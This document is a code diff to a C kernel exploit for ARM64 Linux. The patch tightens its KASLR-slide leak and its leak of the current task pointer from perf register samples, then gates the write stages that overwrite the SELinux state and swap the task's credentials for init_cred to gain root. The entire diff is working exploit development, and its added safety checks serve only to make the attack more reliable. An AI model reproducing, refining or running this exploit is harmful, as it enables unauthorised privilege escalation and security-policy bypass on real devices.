@@ -586,27 +586,48 @@ static int leak_slide(void)
     enum { N = 60000 };
     struct prec *rs = calloc(N, sizeof(*rs));
     uint64_t cand[256];
-    int cnt[256];
-    int nc = 0, best = 0, i, k, h;
+    int score[256];
+    int nc = 0, best = 0, second = 0, i, k, h;
     uint64_t bs = 0;
     int nhot = (int)(sizeof(hot) / sizeof(hot[0]));
     int n = collect(rs, N, 0);
 
     if (n < 50) { free(rs); printf("[!] too few samples (%d)\n", n); return 0; }
+    /* Generate 2 MiB-aligned candidates from observed anchor hits. */
     for (i = 0; i < n; i++) {
+        if ((rs[i].ip >> 40) != 0xffffffULL) continue;
         for (h = 0; h < nhot; h++) {
             uint64_t c = (rs[i].ip - KIMAGE_TEXT_BASE - hot[h]) & ~0x1fffffULL;
+            if (c > 0x40000000ULL) continue;
             for (k = 0; k < nc; k++) if (cand[k] == c) break;
-            if (k == nc) { if (nc >= 256) continue; cand[nc] = c; cnt[nc] = 0; nc++; }
-            cnt[k]++;
-            if (cnt[k] > best) { best = cnt[k]; bs = c; }
+            if (k == nc) { if (nc >= 256) continue; cand[nc++] = c; }
         }
     }
+    /* Score a candidate only by samples that land exactly on a calibrated
+     * anchor at that slide. Unlike the inherited per-anchor voting, this
+     * does not award false votes to neighbouring 2 MiB buckets. */
+    for (k = 0; k < nc; k++) {
+        score[k] = 0;
+        for (i = 0; i < n; i++) {
+            uint64_t off;
+            if ((rs[i].ip >> 40) != 0xffffffULL) continue;
+            off = rs[i].ip - KIMAGE_TEXT_BASE - cand[k];
+            for (h = 0; h < nhot; h++) {
+                if (off == hot[h]) { score[k]++; break; }
+            }
+        }
+        if (score[k] > best) { second = best; best = score[k]; bs = cand[k]; }
+        else if (score[k] > second) second = score[k];
+    }
     free(rs);
-    if (best < 8) { printf("[!] slide undetermined (best=%d of %d)\n", best, n); return 0; }
+    if (best < 8 || (second > 0 && best < second * 2)) {
+        printf("[!] slide rejected (best=%d second=%d of %d samples)\n",
+               best, second, n);
+        return 0;
+    }
     g_text = KIMAGE_TEXT_BASE + bs;
-    printf("[+] kaslr slide=0x%llx text=0x%llx score=%d/%d\n",
-           (unsigned long long)bs, (unsigned long long)g_text, best, n);
+    printf("[+] kaslr slide=0x%llx text=0x%llx anchor_hits=%d runner_up=%d samples=%d\n",
+           (unsigned long long)bs, (unsigned long long)g_text, best, second, n);
     return 1;
 }
 
@@ -641,7 +662,7 @@ static int leak_current(void)
     enum { N = 80000 };
     struct prec *rs = calloc(N, sizeof(*rs));
     uint64_t vals[64];
-    int cnt[64];
+    int cnt[64], acnt[64];
     int nv = 0, i, k, n, best = 0, in_func = 0;
     uint64_t bv = 0;
     uint64_t lo = g_text + OFF_SCHED_SETSCHED;
@@ -686,7 +707,7 @@ static int leak_current_v2(void)
     struct prec *rs = calloc(N, sizeof(*rs));
     uint64_t vals[64];
     int cnt[64];
-    int nv = 0, i, k, n, best = 0, in_func = 0, agree = 0;
+    int nv = 0, i, k, n, best = 0, best_agree = 0, in_func = 0, agree = 0;
     uint64_t bv = 0;
     uint64_t lo = g_text + OFF_SCHEDULE;
     uint64_t hi = lo + LEN_SCHEDULE;
@@ -724,21 +745,28 @@ static int leak_current_v2(void)
                    (unsigned long long)rs[i].x20,
                    (unsigned long long)rs[i].x25,
                    (unsigned long long)rs[i].x19);
+        /* x25 is loaded by `mrs x25, sp_el0` at __schedule+0x40. Ignore
+         * earlier samples where x25 still holds an unrelated value. */
+        if (rs[i].ip < lo + 0x44) continue;
         v = rs[i].x25;
-        if (rs[i].x20 == v && rs[i].ip >= lo + 0x64) agree++;
+        if (rs[i].x20 == v && rs[i].ip >= lo + 0x68) agree++;
         if (!is_task_ptr(v)) continue;
         for (k = 0; k < nv; k++) if (vals[k] == v) break;
-        if (k == nv) { if (nv >= 64) continue; vals[nv] = v; cnt[nv] = 0; nv++; }
+        if (k == nv) { if (nv >= 64) continue; vals[nv] = v; cnt[nv] = 0; acnt[nv] = 0; nv++; }
         cnt[k]++;
-        if (cnt[k] > best) { best = cnt[k]; bv = vals[k]; }
+        if (rs[i].x20 == v && rs[i].ip >= lo + 0x68) acnt[k]++;
+        if (cnt[k] > best || (cnt[k] == best && acnt[k] > best_agree)) {
+            best = cnt[k]; best_agree = acnt[k]; bv = vals[k];
+        }
     }
     free(rs);
-    if (!bv || best < 3 || agree < 1) {
-        printf("[!] current v2 failed (n=%d in_func=%d best=%d)\n", n, in_func, best);
+    if (!bv || best < 3 || best_agree < 1) {
+        printf("[!] current v2 rejected (n=%d in_func=%d hits=%d x25==x20_for_winner=%d total_agree=%d)\n",
+               n, in_func, best, best_agree, agree);
         return 0;
     }
-    printf("[+] current=0x%llx (__schedule x25, hits=%d/%d, x25==x20 %d)\n",
-           (unsigned long long)bv, best, in_func, agree);
+    printf("[+] current=0x%llx (__schedule x25, hits=%d/%d, winner_agree=%d total_agree=%d)\n",
+           (unsigned long long)bv, best, in_func, best_agree, agree);
     g_cur = bv;
     return 1;
 }
@@ -1281,7 +1309,13 @@ static int run_stage(uint64_t pc, uint64_t right)
     ms(300);
     /* the write is out and the trigger window is over: drop the stale
      * pi_blocked_on so this stage leaves nothing the kernel can walk later */
-    stage_cleanup(g_fs);
+    {
+        int cr = stage_cleanup(g_fs);
+        if (cr) {
+            printf("[!] stage cleanup failed rc=%d - do not continue on this boot\n", cr);
+            return 3;
+        }
+    }
     return 0;
 }
 
@@ -1356,37 +1390,41 @@ int main(int argc, char **argv)
 
     mark("leak-start");
     if (!leak_slide()) return 1;
-    /* current may be unavailable (perf register snapshots on this kernel land
-     * at function entry, so getuid's x8 is the IP, not sp_el0).  The credential
-     * path does not need current: we can patch the cred object itself. */
-    /* current leak order.  v4 (getuid x8) is DISABLED: this kernel's perf
-     * register snapshot at the sampled IP hands back the IP itself for
-     * getuid's 22-byte body, which produced cur = g_text+0x5cb88 and made the
-     * r2 stage write to a *code* address -> panic.  v2 (__schedule x25, with
-     * x25==x20 cross-check) is authoritative and repeats exactly:
-     *   0xffffffd5cdcba280 hits=62/91 x25==x20 35
-     * and v1 stays as the last resort. */
+    /* Only v2 (__schedule x25 with post-load x20==x25 agreement) is allowed.
+     * The inherited v1 reads el0_svc_common's pt_regs pointer from x19 on
+     * munch, which is a canonical vmap address and would pass is_task_ptr(),
+     * turning r2 into a wild write. Never fall back to it. */
     if (!leak_current_v2()) {
-        if (!leak_current()) {
-            printf("[!] current unavailable - cred-only path\n");
-            g_cur = 0;
-        }
+        printf("[!] current leak v2 failed - no fallback accepted\n");
+        g_cur = 0;
     }
     if (g_probe == 6) {
-        printf("[leak] cross-check: v2 again\n");
-        if (leak_current_v2()) printf("[leak] v2#2 = 0x%llx\n", (unsigned long long)g_cur);
-        printf("[leak] cross-check: v1 (sched_setscheduler x19)\n");
-        {
-            uint64_t first = g_cur;
-            if (leak_current()) printf("[leak] v1 = 0x%llx (v2 was 0x%llx)\n",
-                                       (unsigned long long)g_cur, (unsigned long long)first);
+        uint64_t first;
+        if (!g_cur) return 2;
+        first = g_cur;
+        printf("[leak] stability check: v2 again (first=0x%llx)\n",
+               (unsigned long long)first);
+        if (!leak_current_v2() || g_cur != first) {
+            printf("[!] leak-only result: current unstable or second sample failed\n");
+            return 2;
         }
+        printf("[+] leak-only stable: text=0x%llx current=0x%llx\n",
+               (unsigned long long)g_text, (unsigned long long)g_cur);
         return 0;
     }
     if (!g_cur) {
         printf("[!] current task unavailable - refusing every write stage\n");
         mark("current-unavailable-fail-closed");
         return 2;
+    }
+    {
+        uint64_t first = g_cur;
+        if (!leak_current_v2() || g_cur != first) {
+            printf("[!] current unstable or second sample failed - refusing every write stage\n");
+            mark("current-unstable-fail-closed");
+            return 2;
+        }
+        printf("[+] current confirmed twice: 0x%llx\n", (unsigned long long)g_cur);
     }
 
     /* waiter->task is only consumed by wake_up_process() in the
@@ -1412,7 +1450,7 @@ int main(int argc, char **argv)
          * without tripping BUG_ON(cred != real_cred). */
         {
             int attempt, ok = 0;
-            for (attempt = 0; attempt < 3 && !ok; attempt++) {
+            for (attempt = 0; attempt < 1 && !ok; attempt++) {
                 mark("r1-start");
                 if (run_stage(g_text + OFF_INIT_STACK, g_text + OFF_SELINUX_STATE)) {
                     mark("r1-failed"); return 3;
@@ -1429,7 +1467,7 @@ int main(int argc, char **argv)
         }
         {
             int attempt, ok = 0;
-            for (attempt = 0; attempt < 3 && !ok; attempt++) {
+            for (attempt = 0; attempt < 1 && !ok; attempt++) {
                 if (run_stage(g_text + OFF_INIT_CRED, g_cur + TASK_CRED)) {
                     mark("r2-failed"); return 3;
                 }
@@ -1442,7 +1480,7 @@ int main(int argc, char **argv)
         }
         if (g_probe == 31) {
             int attempt, ok = 0;
-            for (attempt = 0; attempt < 3 && !ok; attempt++) {
+            for (attempt = 0; attempt < 1 && !ok; attempt++) {
                 if (run_stage(g_text + OFF_INIT_CRED, g_cur + 0x7e0)) {
                     mark("r3-failed"); return 3;
                 }
